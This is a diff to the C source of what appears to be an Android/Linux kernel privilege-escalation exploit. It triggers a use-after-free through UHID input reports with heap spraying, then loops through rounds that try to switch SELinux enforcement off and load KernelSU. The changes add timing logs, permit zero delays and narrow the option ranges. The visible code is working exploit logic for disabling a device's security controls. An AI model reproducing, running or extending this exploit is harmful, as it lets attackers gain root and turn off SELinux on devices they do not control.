@@ -939,6 +939,10 @@ static void build_direct_uaf(unsigned char *buf, size_t len,
     memcpy(buf + DEV_VALS, &vals_target, 8);
 }
 
+/* Timestamp of the last completed UHID input report (the write trigger)
+ * so the AVC loop can report real elapsed milliseconds. */
+static long g_uaf_trigger_ts_ms;
+
 static void sleep_ms_exact(long ms) {
     if (ms <= 0)
         return;
@@ -987,6 +991,7 @@ static int direct_uaf_write_ex(unsigned long long target, long spray_n,
 
         if (uhid_input_raw(fd_p, rep, sizeof(rep)) < 0)
             goto out;
+        g_uaf_trigger_ts_ms = now_ms();
     }
     usleep(150000);
     rc = 0;
@@ -2021,6 +2026,16 @@ static int parse_avc_mode_name(const char *m) {
     return -1;
 }
 
+static const char *avc_mode_name(int m) {
+    if (m == 0)
+        return "newest";
+    if (m == 1)
+        return "allcand";
+    if (m == 2)
+        return "percan";
+    return "classic";
+}
+
 static int parse_cpu_spec(const char *spec, int *mask_out) {
     char cbuf[64];
     int mask = 0;
@@ -2180,9 +2195,9 @@ int main(int argc, char **argv) {
             syms = argv[i];
         } else if (!strcmp(argv[i], "--patch-delay")) {
             if (i + 1 >= argc ||
-                parse_long_range(argv[++i], 5, 500,
+                parse_long_range(argv[++i], 0, 500,
                                  &patch_delay_ms) != 0) {
-                fprintf(stderr, "[-] invalid --patch-delay (5..500)\n");
+                fprintf(stderr, "[-] invalid --patch-delay (0..500)\n");
                 return 2;
             }
         } else if (!strcmp(argv[i], "--avc-mode")) {
@@ -2206,9 +2221,9 @@ int main(int argc, char **argv) {
                     size_t tl;
                     char tk[64];
                     int md;
-                    long rp, dm = 0;
+                    long rp, dm = -1;
 
-                    if (avc_sched_n >= 32) {
+                    if (avc_sched_n >= 16) {
                         fprintf(stderr, "[-] --avc-schedule: too many rounds\n");
                         return 2;
                     }
@@ -2235,10 +2250,10 @@ int main(int argc, char **argv) {
                     }
                     md = parse_avc_mode_name(tk);
                     if (md < 0 ||
-                        parse_long_range(c1 + 1, 1, 32, &rp) != 0 ||
-                        (delay_s && parse_long_range(delay_s, 1, 500,
+                        parse_long_range(c1 + 1, 1, 16, &rp) != 0 ||
+                        (delay_s && parse_long_range(delay_s, 0, 500,
                                                      &dm) != 0) ||
-                        avc_sched_n + (int)rp > 32) {
+                        avc_sched_n + (int)rp > 16) {
                         fprintf(stderr, "[-] --avc-schedule: invalid entry\n");
                         return 2;
                     }
@@ -2258,8 +2273,8 @@ int main(int argc, char **argv) {
             }
         } else if (!strcmp(argv[i], "--attempts")) {
             if (i + 1 >= argc ||
-                parse_long_range(argv[++i], 1, 64, &attempts) != 0) {
-                fprintf(stderr, "[-] invalid --attempts (1..64)\n");
+                parse_long_range(argv[++i], 1, 16, &attempts) != 0) {
+                fprintf(stderr, "[-] invalid --attempts (1..16)\n");
                 return 2;
             }
         } else if (!strcmp(argv[i], "--ksud-mode")) {
@@ -2629,6 +2644,8 @@ int main(int argc, char **argv) {
     int final_stage_ok = 0;
 
     int avc_ok = 0;
+    long avc_t0_ms = now_ms();
+    int avc_rounds_done = 0;
 
 #ifndef DITING_NO_KSU
     setenv("KSUD_MODE", ksud_mode ? "late-load" : "finit_module", 1);
@@ -2662,6 +2679,7 @@ int main(int argc, char **argv) {
         } rb;
         uint32_t enf = 0xffffffffu;
 
+        avc_rounds_done++;
         memset(&rb, 0, sizeof(rb));
         if (write(go, "B", 1) != 1)
             break;
@@ -2701,10 +2719,10 @@ int main(int argc, char **argv) {
             if (avc_sched_n > 0) {
                 int idx = (round < avc_sched_n) ? round : (avc_sched_n - 1);
                 cur_mode = avc_sched[idx].mode;
-                if (avc_sched[idx].delay_ms > 0)
+                if (avc_sched[idx].delay_ms >= 0)
                     cur_delay = avc_sched[idx].delay_ms;
             }
-            if (cur_delay < 5)   cur_delay = 5;
+            if (cur_delay < 0)   cur_delay = 0;
             if (cur_delay > 500) cur_delay = 500;
             if (avc_sched_n > 0)
                 printf("[*] avc: hybrid round=%d cur_mode=%d cur_delay=%d (sched_n=%d)\n",
@@ -2722,6 +2740,10 @@ int main(int argc, char **argv) {
                 sleep_ms_exact(cur_delay);
                 if (write(go, "R", 1) == 1 &&
                     read_full(st, &enf, sizeof(enf)) == 0) {
+                    printf("[timing] avc round=%d mode=%s delay=%d "
+                           "elapsed=%ldms try=1 enf=%u cand=%d\n",
+                           round + 1, avc_mode_name(cur_mode), cur_delay,
+                           now_ms() - g_uaf_trigger_ts_ms, enf, ci);
                     printf("[*] avc: newest-cand[%d] enforce=%u\n",
                            ci, enf);
                     if (enf == 0) avc_ok = 1;
@@ -2742,6 +2764,10 @@ int main(int argc, char **argv) {
                 sleep_ms_exact(cur_delay);
                 if (write(go, "R", 1) == 1 &&
                     read_full(st, &enf, sizeof(enf)) == 0) {
+                    printf("[timing] avc round=%d mode=%s delay=%d "
+                           "elapsed=%ldms try=1 enf=%u\n",
+                           round + 1, avc_mode_name(cur_mode), cur_delay,
+                           now_ms() - g_uaf_trigger_ts_ms, enf);
                     printf("[*] avc: allcand(%d) sweep enforce=%u\n",
                            rep_n, enf);
                     if (enf == 0) avc_ok = 1;
@@ -2760,6 +2786,10 @@ int main(int argc, char **argv) {
                             break;
                         if (read_full(st, &enf, sizeof(enf)) != 0)
                             break;
+                        printf("[timing] avc round=%d mode=%s delay=%d "
+                               "elapsed=%ldms try=%d enf=%u cand=%d\n",
+                               round + 1, avc_mode_name(cur_mode), cur_delay,
+                               now_ms() - g_uaf_trigger_ts_ms, t + 1, enf, ci);
                         printf("[*] avc: percan[%d] try %d enforce=%u\n",
                                ci, t + 1, enf);
                         if (enf == 0) avc_ok = 1;
@@ -2775,6 +2805,10 @@ int main(int argc, char **argv) {
                 sleep_ms_exact(cur_delay);
                 if (write(go, "R", 1) == 1 &&
                     read_full(st, &enf, sizeof(enf)) == 0) {
+                    printf("[timing] avc round=%d mode=%s delay=%d "
+                           "elapsed=%ldms try=1 enf=%u cand=0\n",
+                           round + 1, avc_mode_name(cur_mode), cur_delay,
+                           now_ms() - g_uaf_trigger_ts_ms, enf);
                     printf("[*] avc: classic[0] enforce=%u\n", enf);
                     if (enf == 0) avc_ok = 1;
                 }
@@ -2784,6 +2818,9 @@ int main(int argc, char **argv) {
             continue;
         break;
     }
+    printf("[timing] avc total=%ldms rounds=%d result=%s\n",
+           now_ms() - avc_t0_ms, avc_rounds_done,
+           avc_ok ? "ok" : "fail");
     if (!avc_ok) {
         fprintf(stderr, "[-] avc: setenforce grant failed\n");
         /* Do not tear down devices or spray on the failure path: another
